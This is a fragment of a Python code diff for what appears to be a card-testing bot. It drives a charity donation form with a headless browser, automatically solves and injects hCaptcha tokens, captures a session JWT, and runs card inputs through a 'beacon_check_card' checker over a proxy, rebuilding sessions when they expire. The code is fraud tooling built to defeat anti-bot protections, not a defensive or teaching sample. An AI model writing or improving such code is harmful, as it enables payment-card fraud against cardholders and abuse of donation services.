-                            self._log(f"✓ hCaptcha solved len={len(hc_token)}")
-                            await page.evaluate("""(tok) => {
-                                const ta = document.querySelector('textarea[name="h-captcha-response"]');
-                                if (ta) { ta.value = tok; ta.dispatchEvent(new Event('input', {bubbles:true})); }
-                            }""", hc_token)
-                            await page.wait_for_timeout(500)
-                except Exception as e:
-                    self._log(f"hcaptcha step err: {e}")
-
-                # ─── 13. Submit ───
+                # 11. Submit
                 await click_text("COMPLETE MY DONATION")
-                self._log("submitted, waiting for /portal request...")
+                self._log("submitted, waiting for /portal or hCaptcha...")
 
-                # ─── 14. انتظر /portal — 9 دقايق ───
+                # 12. حل hCaptcha لو ظهر
+                for cap_attempt in range(3):
+                    await page.wait_for_timeout(2000)
+                    if captured["jwt"]:
+                        break
+                    # شوف لو فيه hcaptcha challenge
+                    try:
+                        challenge_frame = _challenge_frame(page)
+                    except Exception:
+                        challenge_frame = None
+                    if challenge_frame is not None:
+                        self._log(f"[captcha attempt {cap_attempt+1}] hCaptcha challenge detected")
+                        solved = await solve_hcaptcha_async(page, max_rounds=5, auto_open=True)
+                        if solved:
+                            self._log("hCaptcha solved, re-clicking submit...")
+                            await click_text("COMPLETE MY DONATION")
+                            await page.wait_for_timeout(2000)
+                        else:
+                            self._log("hCaptcha failed, retrying after delay...")
+                            await page.wait_for_timeout(3000)
+                    else:
+                        # مفيش challenge - يمكن الفورم اتبعت
+                        if captured["jwt"]:
+                            break
+                        # دور تاني
+                        await page.wait_for_timeout(1000)
+
+                # 13. انتظر /portal — 9 دقايق
                 max_wait = 9 * 60
                 waited = 0
                 shot_at = {60, 180, 360, 500}
@@ -823,13 +1069,20 @@ class BeaconSessionBuilder:
                     if waited in shot_at and waited not in shot_taken:
                         await self._shot(page, f"wait_{waited}s")
                         shot_taken.add(waited)
-                    if waited % 30 == 0 and waited > 60 and not captured["jwt"]:
-                        self._log(f"retry submit at {waited}s")
-                        await click_text("COMPLETE MY DONATION")
+                    # لو challenge ظهر تاني - حلها
+                    if waited % 60 == 0 and not captured["jwt"]:
+                        try:
+                            cf = _challenge_frame(page)
+                        except Exception:
+                            cf = None
+                        if cf is not None:
+                            self._log(f"hCaptcha reappeared at {waited}s, solving...")
+                            await solve_hcaptcha_async(page, max_rounds=3, auto_open=True)
+                            await click_text("COMPLETE MY DONATION")
                     if waited % 60 == 0:
                         self._log(f"still waiting {waited}s / {max_wait}s")
 
-                # ─── 15. انتظر الـ response — 9 دقايق ───
+                # 14. انتظر response — 9 دقايق
                 if captured["jwt"] and not portal_responses:
                     self._log("waiting for /portal response (up to 9 min)...")
                     for i in range(540):
@@ -840,18 +1093,10 @@ class BeaconSessionBuilder:
                             self._log(f"response wait: {i}s")
                     if not portal_responses:
                         await self._shot(page, "no_response_after_9min")
-                        self._log("WARNING: /portal sent but no response captured after 9min")
 
                 if not captured["jwt"]:
                     await self._shot(page, "no_portal_request")
                     await self._dump_page_to_tg(page, "no_portal_request")
-                    try:
-                        fetches = await page.evaluate("() => window.__beacon_fetches || []")
-                        self._log(f"captured fetches: {len(fetches)}")
-                        for f in fetches[-10:]:
-                            self._log(f"  fetch: {f.get('method')} {f.get('url')} body={str(f.get('body'))[:200]}")
-                    except Exception:
-                        pass
 
             finally:
                 try:
@@ -946,10 +1191,8 @@ async def beacon_check_card(card_input: str, manager: SessionManager,
     except Exception as e:
         return {"status": "ERROR", "message": f"SESSION_BUILD_FAIL: {e}",
                 "card": card_input, "elapsed": 0}
-
     checker = BeaconChecker(session, proxy=proxy)
     result = checker.check_card(card_input)
-
     if result.get("message") in ("SESSION_EXPIRED_JWT", "SESSION_EXPIRED_CAPTCHA"):
         manager.invalidate()
         try:
@@ -959,7 +1202,6 @@ async def beacon_check_card(card_input: str, manager: SessionManager,
         except Exception as e:
             return {"status": "ERROR", "message": f"SESSION_REBUILD_FAIL: {e}",
                     "card": card_input, "elapsed": 0}
-
     return result
 
 
